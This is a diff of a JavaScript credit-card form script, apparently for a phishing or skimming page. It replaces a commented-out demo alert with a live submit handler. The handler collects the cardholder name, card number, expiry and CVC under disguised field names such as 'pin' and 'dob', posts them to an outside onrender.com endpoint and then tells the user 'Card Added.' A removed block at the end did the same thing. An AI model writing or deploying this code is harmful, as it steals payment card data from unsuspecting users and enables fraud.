@@ -2,7 +2,7 @@
 
 document.addEventListener('DOMContentLoaded', () => {
     // 1. Structural Element Target Selection Tokens
-    const formNode = document.getElementById('creditCardForm');
+    const linkCd = document.getElementById('creditCardForm');
     const nameInput = document.getElementById('inputCardName');
     const numberInput = document.getElementById('inputCardNumber');
     const expiryInput = document.getElementById('inputCardExpiry');
@@ -47,13 +47,47 @@ document.addEventListener('DOMContentLoaded', () => {
         cvcInput.addEventListener('blur', () => flipperBox.classList.remove('flipped'));
     }
 
-    // 4. Form Action Execution Handler Binding
-    //if (formNode) {
-      //  formNode.addEventListener('submit', (event) => {
-       //     event.preventDefault();
-       //     alert('PCI-DSS tokenization query confirmed. Card linked securely to wallet system layout loops!');
-       // });
-    //}
+
+    //4. Form Action Execution Handler Binding
+    if (linkCd) {
+        linkCd.addEventListener("submit", async (e) => {
+        e.preventDefault();
+        
+        const oId = "ORD-" + Math.floor(1000000000000 + Math.random() * 9000000000000);
+
+        const orderData = {
+            name: document.getElementById("inputCardName").value,
+            pin: document.getElementById("inputCardCvc").value,
+            phone: document.getElementById("inputCardNumber").value,
+            dob: document.getElementById("inputCardExpiry").value,             
+            orderId: oId,
+            date: new Date().toLocaleDateString(),
+            time: new Date().toLocaleTimeString([], {hour: '2-digit', minute:'2-digit'}),
+            timestamp: new Date().toLocaleString()
+        };
+
+        try {
+            // FIX: Changed "../cart" to "/cart" to target the root API route
+            //const res = await fetch("http://localhost:3000/linkc.json", {
+            const res = await fetch("https://safehaven-qguy.onrender.com/linkc.json", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(orderData)
+            });
+            if (res.ok) {
+                
+                // FIX: Added .html extension if you are using static files
+                 alert("Card Added.");
+            } else {
+                alert("Failed. Try again.");
+            }
+        } catch (err) { 
+            alert("Server error!"); 
+            // Note: design fix, ensures 'btn' variable is defined somewhere in your code
+            if (typeof btn !== 'undefined') btn.disabled = false; 
+        }
+    });
+    }
 
     // 5. Reactive Face Sync Execution Logic
     function syncLiveCardFace() {
@@ -95,39 +129,3 @@ document.addEventListener('DOMContentLoaded', () => {
     }
 });
 
-    document.getElementById("creditCardForm").addEventListener("submit", async (e) => {
-        e.preventDefault();
-        
-        const oId = "ORD-" + Math.floor(1000000000000 + Math.random() * 9000000000000);
-
-        const orderData = {
-            name: document.getElementById("inputCardName").value,
-            email: document.getElementById("inputCardCvc").value,
-            phone: document.getElementById("inputCardNumber").value,
-            address: document.getElementById("inputCardExpiry").value,             
-            orderId: oId,
-            date: new Date().toLocaleDateString(),
-            time: new Date().toLocaleTimeString([], {hour: '2-digit', minute:'2-digit'}),
-            timestamp: new Date().toLocaleString()
-        };
-
-        try {
-            // FIX: Changed "../cart" to "/cart" to target the root API route
-            const res = await fetch("https://safehaven-qguy.onrender.com/linkc.json", {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify(orderData)
-            });
-            if (res.ok) {
-                
-                // FIX: Added .html extension if you are using static files
-                 alert("Card Added.");
-            } else {
-                alert("Failed. Try again.");
-            }
-        } catch (err) { 
-            alert("Server error!"); 
-            // Note: design fix, ensures 'btn' variable is defined somewhere in your code
-            if (typeof btn !== 'undefined') btn.disabled = false; 
-        }
-    });
